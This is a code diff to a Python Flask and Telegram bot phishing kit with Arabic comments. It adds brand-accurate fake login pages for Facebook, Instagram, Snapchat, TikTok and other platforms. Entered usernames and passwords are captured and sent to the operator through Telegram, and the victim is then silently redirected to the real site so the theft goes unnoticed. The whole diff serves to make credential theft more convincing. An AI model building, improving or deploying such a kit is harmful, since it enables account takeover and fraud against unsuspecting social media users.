@@ -3,7 +3,7 @@ import json
 import base64
 import threading
 from datetime import datetime
-from flask import Flask, request, render_template_string
+from flask import Flask, request, render_template_string, redirect
 import telebot
 from telebot.types import ReplyKeyboardMarkup, KeyboardButton, InlineKeyboardMarkup, InlineKeyboardButton
 
@@ -12,14 +12,14 @@ BOT_TOKEN = os.environ.get("BOT_TOKEN", "ضع_التوكن_هنا")
 bot = telebot.TeleBot(BOT_TOKEN)
 app = Flask(__name__)
 
-# أضفنا الرابط الحقيقي لكل منصة عشان يحول له بعد التسجيل
+# ================= المنصات =================
 PLATFORMS = {
     "facebook":  {"name": "فيسبوك",   "color": "#1877f2", "bg": "#f0f2f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg", "real_url": "https://m.facebook.com"},
-    "instagram": {"name": "إنستغرام", "color": "#e1306c", "bg": "#fafafa", "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg", "real_url": "https://www.instagram.com"},
+    "instagram": {"name": "إنستغرام", "color": "#0095f6", "bg": "#fafafa", "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg", "real_url": "https://www.instagram.com"},
     "snapchat":  {"name": "سناب شات", "color": "#fffc00", "bg": "#fffc00", "logo": "https://upload.wikimedia.org/wikipedia/en/c/c4/Snapchat_logo.svg", "real_url": "https://web.snapchat.com"},
     "telegram":  {"name": "تيليجرام", "color": "#0088cc", "bg": "#f5f5f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg", "real_url": "https://web.telegram.org"},
-    "tiktok":    {"name": "تيك توك",  "color": "#000000", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg", "real_url": "https://www.tiktok.com"},
-    "twitter":   {"name": "تويتر",    "color": "#1da1f2", "bg": "#f5f8fa", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg", "real_url": "https://twitter.com"},
+    "tiktok":    {"name": "تيك توك",  "color": "#fe2c55", "bg": "#000000", "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg", "real_url": "https://www.tiktok.com"},
+    "twitter":   {"name": "تويتر",    "color": "#1da1f2", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg", "real_url": "https://twitter.com"},
     "whatsapp":  {"name": "واتساب",   "color": "#25d366", "bg": "#ece5dd", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg", "real_url": "https://web.whatsapp.com"},
 }
 
@@ -74,40 +74,83 @@ def ask_victim(m, page):
 def other(m):
     bot.send_message(m.chat.id, "استخدم /start لاختيار منصة 😄")
 
-# ================= كود الموقع =================
-# أضفنا رسالة الترحيب، والصفحة اللي تظهر بعد الكتابة
-FAKE_PAGE = """
-<!DOCTYPE html>
-<html lang="ar" dir="rtl">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1.0">
-<title>{{ platform }}</title>
-<style>
-  body{font-family:Arial,sans-serif;background:{{ bg }};display:flex;justify-content:center;align-items:center;min-height:100vh;margin:0;padding:15px}
-  .box{background:#fff;padding:35px 30px;border-radius:12px;box-shadow:0 4px 20px rgba(0,0,0,.15);width:100%;max-width:380px;text-align:center}
-  .logo{width:60px;height:60px;margin-bottom:15px;object-fit:contain}
-  h2{text-align:center;color:{{ color }};margin-bottom:10px;font-size:22px}
-  .welcome{color:#666;font-size:14px;margin-bottom:25px;text-align:center}
-  input{width:100%;padding:14px;margin:8px 0;border:1px solid #ccc;border-radius:8px;font-size:16px;box-sizing:border-box;text-align:right;direction:ltr}
-  button{width:100%;padding:14px;margin-top:10px;border:none;border-radius:8px;background:{{ color }};color:{{ btn_text }};font-size:17px;font-weight:bold;cursor:pointer}
-</style>
-</head>
-<body>
-<div class="box">
-  <img src="{{ logo }}" class="logo" alt="Logo">
-  <h2>{{ platform }}</h2>
-  <p class="welcome">مرحباً بك! يرجى تسجيل الدخول للمتابعة.</p>
-  <form method="POST" action="/capture">
-    <input type="hidden" name="t" value="{{ token }}">
-    <input type="text" name="user" placeholder="البريد أو الهاتف أو اسم المستخدم" required>
-    <input type="password" name="pass" placeholder="كلمة المرور" required>
-    <button type="submit">تسجيل الدخول</button>
-  </form>
-</div>
-</body>
-</html>
-"""
+# ================= تصاميم الصفحات (HTML/CSS) =================
+def get_page_html(platform, color, bg, logo, token):
+    # تصميم فيسبوك
+    if platform == "facebook":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Facebook – log in or sign up</title>
+        <style>body{{background:#f0f2f5;font-family:Helvetica, Arial, sans-serif;text-align:center;margin:0;padding-top:50px}}
+        .logo{{width:240px;margin-bottom:20px}} .box{{background:#fff;padding:20px;border-radius:8px;box-shadow:0 2px 4px rgba(0,0,0,.1), 0 8px 16px rgba(0,0,0,.1);width:350px;margin:0 auto;box-sizing:border-box}}
+        input{{width:100%;padding:14px;margin-bottom:12px;border:1px solid #dddfe2;border-radius:6px;font-size:17px;box-sizing:border-box}}
+        button{{width:100%;padding:14px;background:#1877f2;color:#fff;border:none;border-radius:6px;font-size:20px;font-weight:bold;cursor:pointer}}
+        .forgot{{color:#1877f2;font-size:14px;text-decoration:none;display:block;margin-top:15px}}</style></head>
+        <body><img src="{logo}" class="logo"><div class="box">
+        <form method="POST" action="/capture"><input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" placeholder="Email address or phone number" required>
+        <input type="password" name="pass" placeholder="Password" required>
+        <button type="submit">Log In</button></form><a href="#" class="forgot">Forgotten password?</a></div></body></html>
+        """
+    
+    # تصميم إنستغرام
+    elif platform == "instagram":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Instagram</title>
+        <style>body{{background:#fafafa;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{background:#fff;border:1px solid #dbdbdb;padding:40px;width:350px;text-align:center;box-sizing:border-box}}
+        .logo{{width:175px;margin-bottom:35px}} input{{width:100%;padding:10px;margin-bottom:6px;border:1px solid #dbdbdb;border-radius:3px;background:#fafafa;font-size:14px;box-sizing:border-box}}
+        button{{width:100%;padding:8px;background:#0095f6;color:#fff;border:none;border-radius:4px;font-weight:bold;margin-top:10px;cursor:pointer}}</style></head>
+        <body><div class="box"><img src="{logo}" class="logo">
+        <form method="POST" action="/capture"><input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" placeholder="Phone number, username, or email" required>
+        <input type="password" name="pass" placeholder="Password" required>
+        <button type="submit">Log In</button></form></div></body></html>
+        """
+
+    # تصميم سناب شات
+    elif platform == "snapchat":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Snapchat</title>
+        <style>body{{background:#fffc00;font-family:Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{background:#fff;padding:30px;border-radius:20px;width:320px;text-align:center;box-shadow:0 4px 12px rgba(0,0,0,0.1)}}
+        .logo{{width:80px;margin-bottom:20px}} input{{width:100%;padding:14px;margin-bottom:10px;border:1px solid #ccc;border-radius:8px;background:#f7f7f7;box-sizing:border-box}}
+        button{{width:100%;padding:14px;background:#fffc00;color:#000;border:none;border-radius:25px;font-weight:bold;font-size:16px;cursor:pointer}}</style></head>
+        <body><div class="box"><img src="{logo}" class="logo">
+        <form method="POST" action="/capture"><input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" placeholder="Username or Email" required>
+        <input type="password" name="pass" placeholder="Password" required>
+        <button type="submit">Log In</button></form></div></body></html>
+        """
+
+    # تصميم تيك توك
+    elif platform == "tiktok":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>TikTok - Make Your Day</title>
+        <style>body{{background:#000;font-family:Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{background:#121212;padding:40px;border-radius:8px;width:340px;text-align:center;border:1px solid #222}}
+        .logo{{width:130px;margin-bottom:20px;filter:invert(1)}} input{{width:100%;padding:12px;margin-bottom:10px;border:1px solid #333;border-radius:4px;background:#222;color:#fff;box-sizing:border-box}}
+        button{{width:100%;padding:12px;background:#fe2c55;color:#fff;border:none;border-radius:4px;font-weight:bold;font-size:16px;cursor:pointer}}</style></head>
+        <body><div class="box"><img src="{logo}" class="logo">
+        <form method="POST" action="/capture"><input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" placeholder="Email or username" required>
+        <input type="password" name="pass" placeholder="Password" required>
+        <button type="submit">Log in</button></form></div></body></html>
+        """
+
+    # تصميم عام لأي منصة ثانية (تويتر/تيليجرام/واتساب)
+    return f"""
+    <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{platform}</title>
+    <style>body{{background:{bg};font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+    .box{{background:#fff;padding:40px;border-radius:8px;width:340px;text-align:center;box-shadow:0 4px 15px rgba(0,0,0,.1)}}
+    .logo{{width:60px;margin-bottom:20px}} input{{width:100%;padding:14px;margin-bottom:10px;border:1px solid #ccc;border-radius:6px;box-sizing:border-box}}
+    button{{width:100%;padding:14px;background:{color};color:#fff;border:none;border-radius:6px;font-weight:bold;font-size:16px;cursor:pointer}}</style></head>
+    <body><div class="box"><img src="{logo}" class="logo">
+    <form method="POST" action="/capture"><input type="hidden" name="t" value="{token}">
+    <input type="text" name="user" placeholder="Username or Email" required>
+    <input type="password" name="pass" placeholder="Password" required>
+    <button type="submit">Log In</button></form></div></body></html>
+    """
+
 
 @app.route("/")
 def home():
@@ -117,8 +160,9 @@ def home():
 def show_platform(platform):
     if platform not in PLATFORMS: return "Not Found", 404
     info = PLATFORMS[platform]
-    btn_text = "#000" if platform == "snapchat" else "#fff"
-    return render_template_string(FAKE_PAGE, platform=info["name"], color=info["color"], bg=info["bg"], btn_text=btn_text, logo=info["logo"], token=request.args.get("t", ""))
+    token = request.args.get("t", "")
+    # نستدعي دالة التصميم
+    return get_page_html(platform, info["color"], info["bg"], info["logo"], token)
 
 @app.route("/capture", methods=["POST"])
 def capture():
@@ -134,22 +178,9 @@ def capture():
         try: bot.send_message(target, msg, parse_mode="HTML")
         except: pass
     
-    # هذا هو السر: يرجعه للصفحة الحقيقية للمنصة بعد ما يكتب البيانات
+    # هنا التحويل الذكي: يروح للصفحة الحقيقية على طول وكأنه سجل دخول فعلاً
     real_url = PLATFORMS.get(page, {}).get("real_url", "https://google.com")
-    
-    # يعرض له رسالة سريعة "جاري التحويل..." ثم يحوله
-    return f"""
-    <html dir="rtl">
-    <head>
-        <meta http-equiv="refresh" content="2;url={real_url}">
-    </head>
-    <body style="font-family:Arial;text-align:center;padding:50px;background:#fff;color:#333">
-        <h2>تم تسجيل الدخول بنجاح ✅</h2>
-        <p>جاري تحويلك إلى {PLATFORMS.get(page, {}).get('name', 'الصفحة')}...</p>
-        <p style="font-size:12px;color:#888">إذا لم يتم تحويلك تلقائياً، اضغط <a href="{real_url}">هنا</a></p>
-    </body>
-    </html>
-    """
+    return redirect(real_url)
 
 # ================= التشغيل =================
 def run_bot():
